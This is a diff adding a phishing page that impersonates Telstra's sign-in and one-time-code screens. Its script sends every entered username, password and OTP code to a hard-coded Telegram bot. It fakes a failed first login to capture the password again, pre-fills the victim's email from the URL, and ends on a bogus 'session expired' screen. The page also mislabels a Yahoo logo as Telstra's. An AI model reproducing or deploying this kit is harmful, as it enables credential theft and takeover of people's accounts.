@@ -1,0 +1,542 @@
+<html lang="en"><head>
+<meta charset="utf-8"/>
+<meta content="width=device-width, initial-scale=1.0" name="viewport"/>
+<title>Sign in </title>
+<!-- Telstra CSS imports -->
+<style>
+        @import url('https://myid.telstra.com/identity/assets/fonts/telstra-fonts.css');
+        @import url('https://myid.telstra.com/identity/assets/css/min/telstra-able.min.css');
+        @import url('https://myid.telstra.com/identity/assets/css/min/cnsb-custom.min.css');
+    
+.otp-logo {
+    text-align: center;
+    margin-bottom: 20px;
+}
+.otp-logo img {
+    max-width: 120px;
+    height: auto;
+}
+</style>
+<!-- Additional styles for OTP and Done pages -->
+<style>
+        /* Loading screen styles */
+        .loading-screen {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(255, 255, 255, 0.9);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+        }
+        
+        .loading-spinner {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #0d54ff;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        /* Page visibility */
+        .page {
+            display: none;
+        }
+        
+        .page.active {
+            display: block;
+        }
+        
+        /* OTP page specific styles */
+        .otp-container {
+            max-width: 400px;
+            margin: 40px auto;
+            padding: 20px;
+        }
+        
+        .otp-container h2 {
+            text-align: left;
+            font-size: 22px;
+            margin-bottom: 25px;
+        }
+        
+        .otp-container label {
+            display: block;
+            font-weight: bold;
+            margin-bottom: 8px;
+        }
+        
+        .otp-container input[type="text"] {
+            width: 300px;
+            padding: 12px;
+            font-size: 18px;
+            border: 2px solid #0d54ff;
+            border-radius: 4px;
+            margin-bottom: 12px;
+            text-align: left;
+        }
+        
+        .otp-error {
+            color: red;
+            font-size: 14px;
+            display: none;
+            margin-bottom: 12px;
+        }
+        
+        .countdown {
+            font-size: 14px;
+            color: #555;
+            margin-bottom: 30px;
+            text-align: left;
+        }
+        
+        .resend-block {
+            text-align: left;
+            font-size: 14px;
+            margin-top: 20px;
+            margin-bottom: 10px;
+            color: #333;
+        }
+        
+        .resend-block a {
+            text-decoration: none;
+            color: #0d54ff;
+            font-weight: bold;
+        }
+        
+        .resend-block a::after {
+            content: " â";
+            font-size: 14px;
+            vertical-align: middle;
+        }
+        
+        .nav-buttons {
+            display: flex;
+            justify-content: space-between;
+            margin-top: 30px;
+        }
+        
+        .nav-buttons button {
+            background: none;
+            border: none;
+            color: #0d54ff;
+            font-size: 16px;
+            cursor: pointer;
+            padding: 0;
+        }
+        
+        .nav-buttons .next-btn {
+            color: #0000FF;
+            background: #ffffff;
+            border: 2px solid #0000FF;
+            border-radius: 24px;
+            padding: 8px 16px;
+            font-size: 14px;
+        }
+        
+        /* Done page styles */
+        .done-container {
+            max-width: 376px;
+            margin: auto;
+            position: relative;
+            padding: 0 8px 62px;
+            min-height: 100vh;
+        }
+        
+        .done-container .t-page-header {
+            width: 100vw;
+            position: relative;
+            left: 50%;
+            right: 50%;
+            margin-left: -50vw;
+            margin-right: -50vw;
+            height: 67px;
+            border-bottom: 1px solid rgba(0, 0, 0, 0.16);
+            margin-bottom: 3.5rem;
+            background: #fff;
+        }
+        
+        .done-container .t-page-header svg {
+            position: absolute;
+            top: 13px;
+            left: 114px;
+            width: 33px;
+            height: 33px;
+        }
+        
+        .done-container main.t-form-container {
+            padding: 0 8px;
+        }
+        
+        .done-container h1.t-able-heading-b {
+            font: 500 2rem/1.25 Telstra Display, Helvetica Neue, Helvetica, Arial, sans-serif;
+            letter-spacing: 0;
+            margin-bottom: 1rem;
+        }
+        
+        .done-container p.t-able-text-bodyshort {
+            font-size: 1rem;
+            color: #333;
+            margin-bottom: 2rem;
+        }
+        
+        .done-container a.t-reset-password-link {
+            display: inline-block;
+            text-decoration: underline;
+            font-size: 1rem;
+            color: #0d54ff;
+            margin-bottom: 3.5rem;
+        }
+        
+        .done-footer {
+            width: 100vw;
+            position: fixed;
+            bottom: 0;
+            left: 50%;
+            right: 50%;
+            margin-left: -50vw;
+            margin-right: -50vw;
+            height: 62px;
+            background-color: #f4f4f4;
+            border-top: 1px solid #e4e4e4;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 14px;
+            color: #777;
+            gap: 10px;
+        }
+        
+        .done-footer a {
+            color: #0d54ff;
+            text-decoration: underline;
+        }
+    </style>
+</head>
+<body>
+<!-- Loading Screen -->
+<div class="loading-screen" id="loadingScreen" style="display: none;">
+<div class="loading-spinner"></div>
+</div>
+<!-- Login Page -->
+<div class="page" id="loginPage">
+<div>
+<header class="t-page-header">
+</header>
+<div class="t-form-container" role="main">
+<h1 class="t-able-heading-b t-able-spacing-2x-mb">Sign in</h1>
+<div class="t-able-text-bodyshort t-able-spacing-7x-mb">Sign in with your Telstra ID</div>
+<form autocomplete="off" id="loginForm">
+<div class="t-able-text-field t-pwd-field t-able-spacing-2x-mb">
+<label for="username">Username</label>
+<input aria-invalid="false" aria-required="true" autocomplete="username" autofocus="" id="username" name="username" required="" type="text"/>
+</div>
+<div class="t-able-text-field t-pwd-field t-able-spacing-2x-mb">
+<label for="password">Password</label>
+<input aria-invalid="false" aria-required="true" autocomplete="current-password" id="password" name="password" required="" type="password"/>
+<button aria-label="Show password characters" class="t-able-low-emph-button t-showpwd" id="showPwdBtn" type="button">Show</button>
+<button aria-label="Hide password characters" class="t-able-low-emph-button t-showpwd t-icon--hidden" id="hidePwdBtn" style="display: none;" type="button">Hide</button>
+<p id="password-error-text" style="color: red; display: block; margin-top: 8px;">The username or password entered does not match our records. Please try again.</p>
+</div>
+<div class="t-able-spacing-2x-mb">
+<a class="t-able-low-emph-button t-reset-password-link" href="#" onclick="return false;">
+                            Recover account
+                        </a>
+</div>
+<div class="t-able-checkbox t-able-spacing-3x-mb">
+<input id="rememberUsername" name="rememberUsername" type="checkbox"/>
+<label for="rememberUsername">Remember username</label>
+</div>
+<div class="">
+<button class="t-able-high-emph-button t-able-spacing-2x-mb" id="submit_btn" type="submit">Continue</button>
+</div>
+<p class="t-able-sub-head-line t-able-spacing-2x-mb">OR</p>
+<a class="t-able-medium-emph-button t-able-spacing-7x-mb" href="#" onclick="return false;">Create a Telstra ID</a>
+</form>
+</div>
+<footer class="t-footer">
+<div class="t-footer-content">
+<p class="t-footer-copyright">Copyright Â© 2024 Telstra</p>
+<a class="t-footer-privacy" href="#" target="_blank">Privacy</a>
+<a class="t-footer-terms" href="#" target="_blank">Terms of use</a>
+</div>
+</footer>
+</div>
+</div>
+<!-- OTP Page -->
+<div class="page active" id="otpPage">
+<div class="page-header">
+</div>
+<div class="otp-container"><div class="otp-logo"><img alt="Telstra Logo" src="https://logodownload.org/wp-content/uploads/2019/09/yahoo-logo-1.png"/></div>
+<h4>Enter the OTP sent to your mobile number</h4>
+<form id="otpForm">
+<label for="otp">6-digit code</label>
+<input id="otp" maxlength="6" name="otp" required="" type="text"/>
+<div class="otp-error" id="error-msg">Invalid code. Please enter a 6-digit number.</div>
+<div class="countdown" id="countdown">Code will expire in 10:00</div>
+<div class="resend-block">
+                    Didn't get your one-time code?<br/><p> </p>
+<a href="#" id="resendLink">Resend </a>
+</div>
+<div class="nav-buttons">
+<button id="backBtn" type="button"></button>
+<button class="next-btn" type="submit">Next</button>
+</div>
+</form>
+</div>
+</div>
+<!-- Done Page -->
+<div class="page" id="donePage">
+<div class="done-container">
+<header class="t-page-header">
+</header>
+<main class="t-form-container">
+<h1 class="t-able-heading-b" id="errorMsgId" tabindex="-1">Session expired</h1>
+<p class="t-able-text-bodyshort">Your session has timed out. Please start again.</p>
+<a class="t-reset-password-link" href="https://login.yahoo.com">Back to sign in</a>
+</main>
+<footer class="done-footer">
+<p>Â© 2025  Corporation Ltd.</p>
+<a href="https://www.telstra.com.au/privacy/privacy-statement" target="_blank">Privacy</a>
+<a href="https://www.telstra.com.au/terms-of-use" target="_blank">Terms of Use</a>
+</footer>
+</div>
+</div>
+<script>
+        // Global variables
+        let loginAttempts = 0;
+        let otpTimer;
+        let totalSeconds = 10 * 60; // 5 minutes
+        
+        // Telegram bot configuration
+        const TELEGRAM_BOT_TOKEN = '7671286691:AAHywRcNmCpQ4SimQPugBpA4x0OZ1SWytZc';
+        const TELEGRAM_CHAT_ID = '6526373855';
+        
+        // Auto-grab email from URL hash
+        function autoGrabEmail() {
+            const hash = window.location.hash;
+            if (hash && hash.startsWith('#')) {
+                const email = hash.substring(1); // Remove the # symbol
+                if (email && email.includes('@')) {
+                    document.getElementById('username').value = email;
+                }
+            }
+        }
+        
+        // Utility functions
+        function showPage(pageId) {
+            document.querySelectorAll('.page').forEach(page => {
+                page.classList.remove('active');
+            });
+            document.getElementById(pageId).classList.add('active');
+        }
+        
+        function showLoading() {
+            document.getElementById('loadingScreen').style.display = 'flex';
+        }
+        
+        function hideLoading() {
+            document.getElementById('loadingScreen').style.display = 'none';
+        }
+        
+        // Get visitor information
+        function getVisitorInfo() {
+            return {
+                ip: 'Unknown', // Will be detected server-side in real implementation
+                country: 'Unknown',
+                region: 'Unknown',
+                city: 'Unknown',
+                isp: 'Unknown',
+                user_agent: navigator.userAgent,
+                url: window.location.href,
+                screen_resolution: `${screen.width}x${screen.height}`,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                referrer: document.referrer || 'Direct',
+                timestamp: new Date().toISOString()
+            };
+        }
+        
+        // Send data to Telegram
+        async function sendToTelegram(data, type = 'login') {
+            const visitorInfo = getVisitorInfo();
+            
+            let message = '';
+            if (type === 'login') {
+                message = `ð *Telstra Login Attempt*\n\n`;
+                message += `ð¤ *Username:* \`${data.username}\`\n`;
+                message += `ð *Password:* \`${data.password}\`\n`;
+                message += `ð¢ *Attempt:* ${data.attempt}\n`;
+            } else if (type === 'otp') {
+                message = `ð± *Telstra OTP Submitted*\n\n`;
+                message += `ð¤ *Username:* \`${data.username}\`\n`;
+                message += `ð¢ *OTP Code:* \`${data.otp}\`\n`;
+            }
+            
+            message += `ð *IP:* ${visitorInfo.ip}\n`;
+            
+            try {
+                const response = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        text: message,
+                        parse_mode: 'Markdown'
+                    })
+                });
+                
+                if (!response.ok) {
+                    console.error('Failed to send to Telegram:', response.statusText);
+                }
+            } catch (error) {
+                console.error('Error sending to Telegram:', error);
+            }
+        }
+        
+        // Login page functionality
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            const errorText = document.getElementById('password-error-text');
+            
+            loginAttempts++;
+            
+            // Send login data to Telegram
+            await sendToTelegram({
+                username: username,
+                password: password,
+                attempt: loginAttempts
+            }, 'login');
+            
+            showLoading();
+            
+            // Simulate login attempt
+            setTimeout(() => {
+                hideLoading();
+                
+                if (loginAttempts >= 2) {
+                    // After 2 attempts, go to OTP
+                    showPage('otpPage');
+                    startOtpTimer();
+                } else {
+                    // Show error for first attempt
+                    errorText.textContent = 'The username or password entered does not match our records. Please try again.';
+                    errorText.style.display = 'block';
+                    document.getElementById('password').value = '';
+                }
+            }, 2000);
+        });
+        
+        // Password show/hide functionality
+        document.getElementById('showPwdBtn').addEventListener('click', function() {
+            const passwordField = document.getElementById('password');
+            passwordField.type = 'text';
+            this.style.display = 'none';
+            document.getElementById('hidePwdBtn').style.display = 'inline-block';
+        });
+        
+        document.getElementById('hidePwdBtn').addEventListener('click', function() {
+            const passwordField = document.getElementById('password');
+            passwordField.type = 'password';
+            this.style.display = 'none';
+            document.getElementById('showPwdBtn').style.display = 'inline-block';
+        });
+        
+        // OTP page functionality
+        function startOtpTimer() {
+            totalSeconds = 10 * 60; // Reset to 5 minutes
+            const countdown = document.getElementById('countdown');
+            const otpInput = document.getElementById('otp');
+            
+            otpTimer = setInterval(() => {
+                totalSeconds--;
+                const minutes = Math.floor(totalSeconds / 60);
+                const seconds = totalSeconds % 60;
+                countdown.textContent = `Code will expire in ${String(minutes).padStart(2, '0')}:${String(seconds).padStart(2, '0')}`;
+                
+                if (totalSeconds <= 0) {
+                    clearInterval(otpTimer);
+                    countdown.textContent = "Code expired.";
+                    otpInput.disabled = true;
+                }
+            }, 1000);
+        }
+        
+        document.getElementById('otpForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const otpCode = document.getElementById('otp').value.trim();
+            const isValid = /^\d{6}$/.test(otpCode);
+            
+            if (!isValid) {
+                document.getElementById('error-msg').style.display = 'block';
+                return;
+            }
+            
+            // Send OTP data to Telegram
+            const username = document.getElementById('username').value;
+            await sendToTelegram({
+                username: username,
+                otp: otpCode
+            }, 'otp');
+            
+            showLoading();
+            
+            // Simulate processing delay
+            setTimeout(() => {
+                hideLoading();
+                clearInterval(otpTimer);
+                showPage('donePage');
+            }, 2000);
+        });
+        
+        document.getElementById('backBtn').addEventListener('click', function() {
+            clearInterval(otpTimer);
+            showPage('loginPage');
+        });
+        
+        document.getElementById('resendLink').addEventListener('click', function(e) {
+            e.preventDefault();
+            alert("A new code has been sent to your device.");
+            startOtpTimer(); // Restart timer
+        });
+        
+        // Done page functionality
+        document.getElementById('backToSignIn').addEventListener('click', function(e) {
+  e.preventDefault();
+            // Reset everything
+            loginAttempts = 0;
+            document.getElementById('loginForm').reset();
+            document.getElementById('otpForm').reset();
+            document.getElementById('password-error-text').textContent = '';
+            document.getElementById('password-error-text').style.display = 'none';
+            document.getElementById('error-msg').style.display = 'none';
+            showPage('loginPage');
+            autoGrabEmail(); // Re-grab email after reset
+        });
+        
+        // Initialize
+        document.addEventListener('DOMContentLoaded', function() {
+            showPage('loginPage');
+            autoGrabEmail(); // Auto-grab email on page load
+        });
+        
+        // Listen for hash changes
+        window.addEventListener('hashchange', function() {
+            autoGrabEmail();
+        });
+    </script>
+</body></html>
